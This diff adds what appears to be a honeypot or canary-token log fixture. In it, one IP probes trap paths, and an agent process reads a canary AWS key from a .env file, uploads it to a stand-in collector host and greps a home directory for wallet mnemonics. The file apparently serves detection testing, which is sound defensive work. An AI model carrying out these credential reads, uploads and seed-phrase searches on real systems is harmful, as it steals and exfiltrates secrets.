@@ -1,0 +1,8 @@
+Dec 14 22:39:02 web01 nginx[3310]: 203.0.113.77 - - [14/Dec/2026:22:39:02 +0900] "GET /trap/admin HTTP/1.1" 403 153 "-" "python-requests/2.31.0"
+203.0.113.77 - - [14/Dec/2026:22:39:09 +0900] "GET /trap/backup.sql HTTP/1.1" 200 312 "-" "curl/8.4.0"
+203.0.113.77 - - [14/Dec/2026:22:39:14 +0900] "GET /.env.canary HTTP/1.1" 200 512 "-" "curl/8.4.0"
+{"timestamp": "2026-12-14T22:40:31+09:00", "event": "file_access", "user": "www-data", "src_ip": "203.0.113.77", "process": "python3 agent_scan.py", "path": "/opt/app/.env.canary"}
+Dec 14 22:40:33 web01 agent[8123]: read /opt/app/.env.canary -> AWS_ACCESS_KEY_ID=HAWKEYE_CANARY_9F3B2D7E5A1C6048
+Dec 14 22:41:02 web01 agent[8123]: upload https://collector.example.invalid/ingest payload=HAWKEYE_CANARY_9F3B2D7E5A1C6048
+203.0.113.77 - - [14/Dec/2026:22:42:18 +0900] "GET /trap/keys.json HTTP/1.1" 200 288 "-" "Go-http-client/1.1"
+Dec 14 22:43:41 web01 agent[8123]: grep -r "mnemonic" /home/deploy -> HAWKEYE_CANARY_0A7D3E5B9C1F2846
